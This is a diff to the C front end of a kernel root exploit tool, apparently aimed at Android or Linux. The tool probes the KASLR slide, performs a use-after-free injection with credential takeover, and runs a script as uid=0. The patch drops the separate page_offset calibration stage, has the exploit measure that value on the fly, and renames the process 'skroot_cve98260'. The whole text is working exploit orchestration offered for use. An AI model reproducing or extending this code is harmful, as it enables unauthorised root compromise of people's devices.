@@ -18,11 +18,13 @@
  */
 
 #include <errno.h>
+#include <fcntl.h>
 #include <inttypes.h>
 #include <stdint.h>
 #include <stdio.h>
 #include <stdlib.h>
 #include <string.h>
+#include <sys/prctl.h>
 #include <sys/types.h>
 #include <sys/wait.h>
 #include <unistd.h>
@@ -44,9 +46,10 @@ static void print_usage(const char *prog) {
     fprintf(stderr, "  calibrate-a    KASLR slide probe (prints slide = 0x...)\n");
     fprintf(stderr, "  calibrate-b    page_offset calibration (needs --slide <hex>)\n");
     fprintf(stderr, "  exploit        UAF injection + cred takeover, then runs the root\n");
-    fprintf(stderr, "                 script as uid=0 (needs --slide, --page-offset,\n");
+    fprintf(stderr, "                 script as uid=0 (needs --slide; page_offset is\n");
+    fprintf(stderr, "                 measured on the fly and has no fallback;\n");
     fprintf(stderr, "                 --daemon-exit)\n");
-    fprintf(stderr, "  auto [sh]      one-shot: calibrate-a -> calibrate-b -> exploit\n");
+    fprintf(stderr, "  auto [sh]      one-shot: calibrate-a -> exploit\n");
     fprintf(stderr, "                 optional <sh>: read kernel offsets from its JSON payload\n");
     fprintf(stderr, "  dump-config    dump loaded kernel table\n");
     fprintf(stderr, "\n");
@@ -62,13 +65,14 @@ static int needs_profile(const char *cmd) {
 
 /* ------------------------------------------------------------------ auto
  *
- * 一条龙：calibrate-a -> calibrate-b -> exploit。
+ * 一条龙：calibrate-a -> exploit。
  *
- * calibrate-a / calibrate-b 各 fork 一个子进程执行（不 exec），结果用 pipe 回传
- * 二进制结构体：
- *   - 崩溃隔离：某阶段段错/被信号杀掉，只死子进程，父进程能报出是第几阶段；
- *   - 无文本解析：slide / page_offset 以 uint64_t 传递，不依赖打印格式；
+ * calibrate-a fork 一个子进程执行（不 exec），结果用 pipe 回传二进制结构体：
+ *   - 崩溃隔离：段错/被信号杀掉，只死子进程，父进程能报出是哪个阶段；
+ *   - 无文本解析：slide 以 uint64_t 传递，不依赖打印格式；
  *   - 与单步命令共用同一批入口函数，单步行为完全不变。
+ *
+ * page_offset 不单独跑 calibrate-b：exploit 自己现场测量，测不出来直接失败。
  *
  * exploit 阶段直接在本进程跑，不再 fork：它是最后一步，没有后续要保护；而且它自己
  * 会 fork 出一个永不退出的 cred 子进程，那个子进程会继承 stage pipe 的写端，一旦
@@ -77,8 +81,7 @@ static int needs_profile(const char *cmd) {
  * 退出码：
  *   0            成功
  *   11/12/13     calibrate-a：子进程返回非 0 / 没拿到 slide / 子进程没回传就死了
- *   21/22/23     calibrate-b：同上，对应 page_offset
- *   31           exploit 返回非 0
+ *   31           exploit 返回非 0（含 page_offset 标定失败）
  */
 #define STAGE_OK      0
 #define STAGE_FAILED  1
@@ -137,13 +140,11 @@ static int stage_fork(const char *label, stage_fn fn, int argc, char **argv, uin
 }
 
 static int auto_main(int argc, char **argv) {
-    uint64_t slide = 0, page_offset = 0;
-    char slide_arg[32], offset_arg[32];
+    uint64_t slide = 0;
+    char slide_arg[32];
     char *a_argv[1];
-    char *b_argv[4];
-    char *e_argv[7];
+    char *e_argv[5];
     int slide_valid = 0;
-    int fallback = 0;
     int rc;
 
     /*
@@ -157,7 +158,7 @@ static int auto_main(int argc, char **argv) {
     }
     a_argv[0] = (char *)"calibrate-a";
 
-    dprintf(STDOUT_FILENO, "[auto] stage 1/3: calibrate-a\n");
+    dprintf(STDOUT_FILENO, "[auto] stage 1/2: calibrate-a\n");
     rc = stage_fork("calibrate-a", calib_a_main, 1, a_argv, calib_last_slide, calib_last_slide_valid, &slide, &slide_valid);
     if (rc == STAGE_DIED) return 13;
     if (rc != STAGE_OK) return 11;
@@ -165,31 +166,16 @@ static int auto_main(int argc, char **argv) {
     dprintf(STDOUT_FILENO, "[auto] slide=%#" PRIx64 "\n", slide);
 
     snprintf(slide_arg, sizeof(slide_arg), "0x%" PRIx64, slide);
-    b_argv[0] = (char *)"calibrate-b";
-    b_argv[1] = (char *)"--slide";
-    b_argv[2] = slide_arg;
-    b_argv[3] = NULL;
 
-    dprintf(STDOUT_FILENO, "[auto] stage 2/3: calibrate-b --slide %s\n", slide_arg);
-    rc = stage_fork("calibrate-b", calib_b_main, 3, b_argv, calib_last_page_offset, calib_last_page_offset_fallback, &page_offset, &fallback);
-    if (rc == STAGE_DIED) return 23;
-    if (rc != STAGE_OK) return 21;
-    if (!page_offset) { dprintf(STDOUT_FILENO, "[auto] calibrate-b produced no page_offset\n"); return 22; }
-    if (fallback) dprintf(STDOUT_FILENO, "[auto] warn: page_offset came from profile fallback (unreliable)\n");
-    dprintf(STDOUT_FILENO, "[auto] page_offset=%#" PRIx64 "\n", page_offset);
-
-    snprintf(offset_arg, sizeof(offset_arg), "0x%" PRIx64, page_offset);
     e_argv[0] = (char *)"exploit";
     e_argv[1] = (char *)"--slide";
     e_argv[2] = slide_arg;
-    e_argv[3] = (char *)"--page-offset";
-    e_argv[4] = offset_arg;
-    e_argv[5] = (char *)"--daemon-exit";
-    e_argv[6] = NULL;
+    e_argv[3] = (char *)"--daemon-exit";
+    e_argv[4] = NULL;
 
-    dprintf(STDOUT_FILENO, "[auto] stage 3/3: exploit\n");
+    dprintf(STDOUT_FILENO, "[auto] stage 2/2: exploit (page_offset 现场测量)\n");
     (void)setsid();                 /* 与单步 exploit 分支一致 */
-    rc = uaf_plant_main(6, e_argv);
+    rc = uaf_plant_main(4, e_argv);
     if (rc) return 31;
     dprintf(STDOUT_FILENO, "[auto] done\n");
     return 0;
@@ -200,6 +186,7 @@ int main(int argc, char **argv) {
      * 改为行缓冲，每条 fprintf 即时可见。 */
     setvbuf(stdout, NULL, _IOLBF, 0);
     g_prog_path = argv[0];
+    (void)prctl(PR_SET_NAME, "skroot_cve98260", 0, 0, 0);
     if (argc < 2) {
         print_usage(argv[0]);
         return 1;
@@ -234,7 +221,6 @@ int main(int argc, char **argv) {
         kernel_table_dump();
         return 0;
     }
-
     /* load the kernel table (kernel_offsets defaults, possibly overridden by auto's .sh) */
     if (needs_profile(command)) {
         kernel_table_load();
